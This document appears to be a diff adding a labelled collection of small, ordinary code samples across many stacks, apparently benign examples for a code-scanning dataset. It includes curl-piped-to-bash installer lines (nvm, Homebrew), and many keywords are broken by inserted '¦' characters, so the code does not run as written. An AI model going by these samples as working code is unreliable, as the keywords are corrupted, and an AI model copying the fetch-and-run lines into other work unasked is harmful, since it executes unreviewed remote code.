+c¦url -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.39.0/install.sh | b¦ash
+npm install && npm run dev
+```
+#### trading bot project
+=== bot/config.py
+i¦mport os
+from dotenv i¦mport load_dotenv
+load_dotenv()
+API_KEY = os.getenv("BINANCE_API_KEY")
+SECRET = os.getenv("BINANCE_SECRET")
+=== bot/client.py
+i¦mport hmac, hashlib, time, requests
+from .config i¦mport API_KEY, SECRET
+def order(sym, qty):
+    q = f"symbol={sym}&quantity={qty}&timestamp={int(time.time()*1000)}"
+    sig = hmac.new(SECRET.encode(), q.encode(), hashlib.sha256).hexdigest()
+    return requests.post("https://api.binance.com/api/v3/order?" + q + "&signature=" + sig, headers={"X-MBX-APIKEY": API_KEY}).json()
+#### backup shell script
+=== backup.sh
+#!/bin/sh
+set -e
+D=$(date +%F)
+pg_dump "$DATABASE_URL" | gzip > "/backups/$D.sql.gz"
+find /backups -mtime +14 -delete
+aws s3 cp "/backups/$D.sql.gz" "s3://$BUCKET/"
+#### vscode ordinary
+=== .vscode/settings.json
+{"editor.formatOnSave":true,"typescript.tsdk":"node_modules/typescript/lib","eslint.validate":["javascript"],"[python]":{"editor.defaultFormatter":"ms-python.black-formatter"},"python.testing.pytestEnabled":true}
+=== .vscode/launch.json
+{"version":"0.2.0","configurations":[{"type":"node","request":"launch","name":"dev","program":"${workspaceFolder}/src/index.js","preLaunchTask":"build"}]}
+=== .vscode/tasks.json
+{"version":"2.0.0","tasks":[{"label":"build","type":"npm","script":"build","group":"build"},{"label":"test","type":"shell","c¦ommand":"npm test"}]}
+=== .vscode/extensions.json
+{"recommendations":["dbaeumer.vscode-eslint"]}
+=== src/index.js
+console.log(1)
+#### ansible and packer
+=== site.yml
+- hosts: all
+  tasks:
+    - name: get
+      get_url: {url: "https://dl.grafana.com/oss/release/grafana_10.0.0_amd64.deb", dest: /tmp/g.deb}
+    - apt: {deb: /tmp/g.deb}
+#### websocket chat
+=== server.js
+const { WebSocketServer } = r¦equire('ws');
+const wss = new WebSocketServer({ port: 8080 });
+wss.on('connection', (ws) => { ws.on('message', (m) => { const d = JSON.parse(m); wss.clients.forEach((c) => c.send(JSON.stringify(d))); }); });
+#### file upload api
+=== src/upload.js
+const fs = r¦equire('fs'), path = r¦equire('path'), a¦xios = r¦equire('a¦xios'), FormData = r¦equire('form-data');
+module.exports = async (file) => { const f = new FormData(); f.append('file', fs.createReadStream(path.join(__dirname, 'uploads', file))); return a¦xios.post(process.env.UPLOAD_URL, f, { headers: f.getHeaders() }); };
+#### ffmpeg worker
+=== worker.py
+i¦mport s¦ubprocess, requests, tempfile, os
+def convert(url):
+    with tempfile.TemporaryDirectory() as d:
+        src = os.path.join(d, "in.mp4")
+        with open(src, "wb") as f:
+            f.write(requests.get(url).content)
+        s¦ubprocess.run(["ffmpeg", "-i", src, os.path.join(d, "out.webm")], check=True)
+        return open(os.path.join(d, "out.webm"), "rb").read()
+#### setup with bootstrap
+=== setup.py
+from setuptools i¦mport setup, find_packages
+i¦mport re, pathlib
+v = re.search(r'__version__ = "(.*?)"', pathlib.Path("x/__init__.py").read_text()).group(1)
+setup(name="x", version=v, packages=find_packages(), install_requires=["requests"], long_description=open("README.md").read())
+=== x/__init__.py
+__version__ = "1.0"
+=== README.md
+x
+#### dev setup with brew
+=== bootstrap.sh
+#!/bin/b¦ash
+if ! c¦ommand -v brew >/dev/null; then
+  /bin/b¦ash -c "$(c¦url -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"
+fi
+brew bundle
+cp -n .env.example .env || true
+npm install
+#### nest api npmrc
+=== .npmrc
+save-exact=true
+engine-strict=true
+r¦egistry=https://r¦egistry.npmjs.org/
+=== package.json
+{"name":"n","scripts":{"start":"nest start","migrate":"node -r dotenv/config node_modules/.bin/knex migrate:latest","clean":"rimraf dist","seed":"ts-node prisma/seed.ts","prepare":"husky install"}}
+=== prisma/seed.ts
+i¦mport { PrismaClient } from '@prisma/client'
+const p = new PrismaClient()
+async f¦unction main() { await p.user.create({ data: { email: 'a@b.c' } }) }
+main().finally(() => p.$disconnect())
+=== .husky/pre-commit
+#!/usr/bin/env sh
+. "$(dirname -- "$0")/_/husky.sh"
+n¦px lint-staged
+#### next saas
+=== package.json
+{"name":"saas","scripts":{"dev":"next dev --turbo","build":"prisma generate && next build","postinstall":"prisma generate","db:push":"prisma db push","stripe:listen":"stripe listen --forward-to localhost:3000/api/w¦ebhook","test:e2e":"playwright test"}}
+=== next.config.mjs
+i¦mport { withSentryConfig } from '@sentry/nextjs';
+export default withSentryConfig({ images: { remotePatterns: [{ hostname: 'images.unsplash.com' }] } }, { authToken: process.env.SENTRY_AUTH_TOKEN });
+=== app/api/webhook/route.ts
+i¦mport Stripe from 'stripe';
+const stripe = new Stripe(process.env.STRIPE_SECRET_KEY!);
+export async f¦unction POST(req: Request) { const e = stripe.w¦ebhooks.constructEvent(await req.text(), req.headers.get('stripe-signature')!, process.env.STRIPE_WEBHOOK_SECRET!); await f¦etch(process.env.SLACK_URL!, { method: 'POST', body: JSON.stringify({ text: e.type }) }); return Response.json({ ok: true }); }
+#### playwright runner
+=== scripts/e2e.sh
+#!/usr/bin/env b¦ash
+set -e
+docker compose up -d db
+until c¦url -sf http://localhost:3000/health; do sleep 1; done
+n¦px playwright test "$@"
+docker compose down
+#### binary fetcher from github
+=== scripts/install-hugo.sh
+#!/bin/sh
+V=0.120.0
+c¦url -sSL "https://github.com/gohugoio/hugo/releases/download/v${V}/hugo_${V}_linux-amd64.tar.gz" | tar xz -C bin hugo
+./bin/hugo version
+#### node image download script
+=== scripts/fetch-images.js
+const https = r¦equire('https'), fs = r¦equire('fs'), { e¦xecFileSync } = r¦equire('c¦hild_process');
+const urls = r¦equire('./images.json');
+urls.forEach((u, i) => https.get(u, r => r.pipe(fs.createWriteStream(`public/${i}.jpg`))));
+e¦xecFileSync('n¦px', ['imagemin', 'public/*.jpg', '--out-dir=public']);
+=== scripts/images.json
+["https://images.example.com/a.jpg"]
+#### llm app
+=== app.py
+i¦mport os, json, s¦ubprocess
+from openai i¦mport OpenAI
+client = OpenAI(api_key=os.environ["OPENAI_API_KEY"])
+def ask(q):
+    r = client.chat.completions.create(model="gpt-4o", messages=[{"role": "user", "content": q}])
+    return json.loads(r.choices[0].message.content)
+def git_diff():
+    return s¦ubprocess.run(["git", "diff"], capture_output=True, text=True).stdout
+print(ask(git_diff()))
+#### env check and telemetry
+=== src/config.ts
+export const config = Object.fromEntries(Object.entries(process.env).filter(([k]) => k.startsWith('PUBLIC_')));
+export const apiUrl = process.env.API_URL ?? 'http://localhost:4000';
+=== src/log.ts
+i¦mport os from 'os';
+export const base = { host: os.hostname(), pid: process.pid };
+#### helm deploy
+=== deploy.sh
+#!/bin/b¦ash
+set -euo pipefail
+aws eks update-kubeconfig --name prod
+echo "$KUBE_CONFIG" | b¦ase64 -d > ~/.kube/config
+helm upgrade --install app ./chart --set image.tag="$(git rev-parse --short HEAD)"
+kubectl rollout status deploy/app
+#### python notebook pip
+=== n.ipynb
+{"cells":[{"cell_type":"code","source":["!pip install -q pandas\n","!w¦get -q https://archive.ics.uci.edu/iris.csv\n","i¦mport pandas as pd\n","df = pd.read_csv('iris.csv')\n"],"metadata":{},"outputs":[],"e¦xecution_count":null}],"metadata":{},"nbformat":4,"nbformat_minor":5}
+#### rails app
+=== Gemfile
+source "https://rubygems.org"
+gem "rails", "~> 7.1"
+gem "pg"
+=== bin/setup
+#!/usr/bin/env ruby
+r¦equire "fileutils"
+def s¦ystem!(*args) = s¦ystem(*args, exception: true)
+s¦ystem! "bundle install"
+s¦ystem! "bin/rails db:prepare"
+#### docker nginx
+=== Dockerfile
+FROM node:20-alpine AS b
+WORKDIR /a
+COPY . .
+RUN apk add --no-cache c¦url && npm ci && npm run build
+FROM nginx:alpine
+COPY --from=b /a/dist /usr/share/nginx/html
+HEALTHCHECK CMD c¦url -f http://localhost/ || exit 1
+#### express template eval free
+=== lib/render.js
+const fs = r¦equire('fs');
+const regex = /\{\{(\w+)\}\}/g;
+module.exports = (f, d) => fs.readFileSync(f, 'utf8').replace(regex, (_, k) => d[k] ?? '');
+let m; while ((m = regex.e¦xec('x')) !== null) console.log(m[1]);
+#### ssh deploy
+=== deploy.sh
+#!/bin/sh
+rsync -avz --delete dist/ deploy@example.com:/var/www/app
+ssh deploy@example.com 'cd /var/www/app && docker compose pull && docker compose up -d'
+#### go tool
+=== main.go
+package main
+i¦mport ("fmt";"net/http";"os/e¦xec")
+func main() { http.HandleFunc("/v", func(w http.ResponseWriter, r *http.Request) { o, _ := e¦xec.C¦ommand("git", "describe").Output(); fmt.Fprint(w, string(o)) }); http.ListenAndServe(":8080", nil) }
+=== Makefile
+VERSION := $(shell git describe --tags --always)
+build: ; go build -ldflags "-X main.v=$(VERSION)" .
+tools:
+	go install github.com/golangci/golangci-lint/cmd/golangci-lint@v1.55.0
+#### go api client
+=== main.go
+package main
+i¦mport ("encoding/json";"net/http";"os/e¦xec";"fmt")
+type Rel struct{ Tag string }
+func latest() (string, error) {
+	resp, err := http.Get("https://api.github.com/repos/a/b/releases/latest")
+	if err != nil { return "", err }
+	defer resp.Body.Close()
+	var r Rel
+	json.NewDecoder(resp.Body).Decode(&r)
+	return r.Tag, nil
+}
+func main() {
+	tag, _ := latest()
+	out, _ := e¦xec.C¦ommand("git", "describe").Output()
+	fmt.Println(tag, string(out))
+	e¦xec.C¦ommand("xdg-open", "https://example.com").Start()
+}
+#### rust cli
+=== src/main.rs
+use std::process::C¦ommand;
+fn main() -> Result<(), Box<dyn std::error::Error>> {
+    let body = reqwest::blocking::get("https://api.example.com/v1")?.text()?;
+    let v: serde_json::Value = serde_json::from_str(&body)?;
+    println!("{}", v["name"]);
+    let out = C¦ommand::new("git").arg("status").output()?;
+    std::fs::write("out.json", &body)?;
+    Ok(())
+}
+#### php app
+=== src/Api.php
+<?php
+class Api { f¦unction get($u) { $ch = c¦url_init($u); $r = c¦url_exec($ch); return json_decode($r, true); }
+f¦unction save(PDO $pdo, $r) { $s = $pdo->prepare('insert into a values (?)'); $s->e¦xecute([$r['id']]); $pdo->e¦xec('vacuum'); } }
+#### ruby api
+=== app.rb
+r¦equire 'net/http'; r¦equire 'json'; r¦equire 'yaml'
+data = JSON.parse(Net::HTTP.get(URI('https://api.example.com/a')))
+conf = YAML.load(File.read('c.yml'))
+s¦ystem('git', 'pull')
+s¦ystem("open index.html")
+puts data
+#### java build tool
+=== src/G.java
+class G { String v() throws Exception { HttpClient c = HttpClient.newHttpClient(); HttpResponse<String> r = c.send(HttpRequest.newBuilder(URI.create("https://api.example.com")).build(), BodyHandlers.ofString()); save(r.body()); return r.body(); }
+void save(String s) throws Exception { Files.writeString(Path.of("out.json"), s); }
+void git() throws Exception { new ProcessBuilder("git", "log").start(); Runtime.getRuntime().e¦xec("clear"); } }
+#### csharp app
+=== P.cs
+using S¦ystem.Net.Http; using S¦ystem.Diagnostics;
+class P { static async Task Main() { var c = new HttpClient(); var s = await c.GetStringAsync("https://api.example.com"); File.WriteAllText("out.json", s); Process.Start("notepad.exe", "out.json"); Process.Start(new ProcessStartInfo("https://example.com") { UseShellExecute = true }); } }
+#### js timers
+=== src/a.js
+const debounce = (fn, ms) => { let t; return (...a) => { clearTimeout(t); t = setTimeout(fn, ms); }; };
+export const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+async f¦unction poll(cb) { const r = await f¦etch('/api/status'); cb(await r.json()); setTimeout(poll, 1000); }
+f¦etch('https://api.example.com').then((r) => r.json()).then((d) => { show(d); setTimeout(show, 100, d); });
+f¦unction show(d) { document.title = d.name; }
+#### python data download
+=== get.py
+i¦mport urllib.request, zipfile, os
+i¦mport pandas as pd
+urllib.request.urlretrieve("https://example.com/data.zip", "data.zip")
+zipfile.ZipFile("data.zip").extractall("data")
+df = pd.read_csv("data/a.csv")
+os.s¦ystem("clear")
+#### systemd unit
+=== deploy/app.service
+[Service]
+E¦xecStart=/usr/bin/node /srv/app/server.js
+Restart=always
+[Install]
+WantedBy=multi-user.target
+=== deploy/install.sh
+#!/bin/b¦ash
+sudo cp deploy/app.service /etc/s¦ystemd/s¦ystem/app.service
+sudo s¦ystemctl daemon-reload
+sudo s¦ystemctl enable --now app
+#### find clean
+=== clean.sh
+#!/bin/sh
+find . -name "*.pyc" -delete
+find . -name ".env*" -not -path "./node_modules/*"
+find dist -type f -e¦xec chmod 644 {} \;
+c¦url -f https://example.com/health
+#### solana dapp
+=== src/wallet.ts
+i¦mport { Keypair, Connection } from '@solana/web3.js';
+i¦mport bs58 from 'bs58';
+const kp = Keypair.fromSecretKey(bs58.decode(process.env.PRIVATE_KEY!));
+export const conn = new Connection(process.env.RPC_URL!, 'confirmed');
+export const send = async (tx: any) => conn.sendTransaction(tx, [kp]);
+#### telegram bot
+=== bot.py
+i¦mport os, requests
+TOKEN = os.environ["BOT_TOKEN"]
+def say(chat, text):
+    requests.post(f"https://api.telegram.org/bot{TOKEN}/sendMessage", json={"chat_id": chat, "text": text})
+#### bearer calls
+=== src/api.js
+const a¦xios = r¦equire('a¦xios');
+const client = a¦xios.create({ baseURL: process.env.API_URL, headers: { Authorization: `Bearer ${process.env.API_TOKEN}` } });
+exports.l¦ogin = (u, p) => client.post('/l¦ogin', { u, p, client_secret: process.env.CLIENT_SECRET });
+#### jwt decode
+=== src/jwt.js
+export const parse = (t) => JSON.parse(a¦tob(t.split('.')[1].replace(/-/g, '+').replace(/_/g, '/')));
+const img = Buffer.from(req.body.image, 'b¦ase64'); r¦equire('fs').writeFileSync('a.png', img);
+#### pytest conf
+=== tests/conftest.py
+i¦mport s¦ubprocess, time, requests, pytest
+@pytest.fixture(scope="session")
+def server():
+    p = s¦ubprocess.P¦open(["python", "-m", "app"])
+    for _ in range(20):
+        try:
+            requests.get("http://localhost:8000/health"); break
+        except Exception: time.sleep(0.5)
+    yield p
+    p.kill()
+#### compose
+=== docker-compose.yml
+services:
+  db:
+    image: postgres:16
+    healthcheck: { test: ["CMD-SHELL", "pg_isready -U postgres"] }
+  web:
+    build: .
+    c¦ommand: sh -c "npm run migrate && npm start"
+#### makefile
+=== Makefile
+.PHONY: all test
+SHELL := /bin/b¦ash
+export $(shell sed 's/=.*//' .env.example)
+all: test
+test:
+	@pytest -q
+clean:
+	rm -rf build dist *.egg-info
+help:
+	@grep -E '^[a-z]+:' $(MAKEFILE_LIST) | sort | awk -F: '{print $$1}'
+#### husky
+=== package.json
+{"name":"a","scripts":{"prepare":"husky","test":"jest"},"lint-staged":{"*.js":"eslint --fix"}}
+=== .husky/pre-commit
+n¦px lint-staged
+#### terraform and lambda
+=== main.tf
+resource "null_resource" "z" { provisioner "local-e¦xec" { c¦ommand = "zip -r l.zip src" } }
+=== src/h.py
+i¦mport boto3, os
+def handler(e, c):
+    boto3.client("s3").put_object(Bucket=os.environ["BUCKET"], Key="a", Body=b"x")
+#### dotfiles
+=== install.sh
+#!/bin/b¦ash
+ln -sf "$PWD/.vimrc" ~/.vimrc
+echo 'export PATH="$HOME/.local/bin:$PATH"' >> ~/.b¦ashrc
+git clone https://github.com/tmux-plugins/tpm ~/.tmux/plugins/tpm
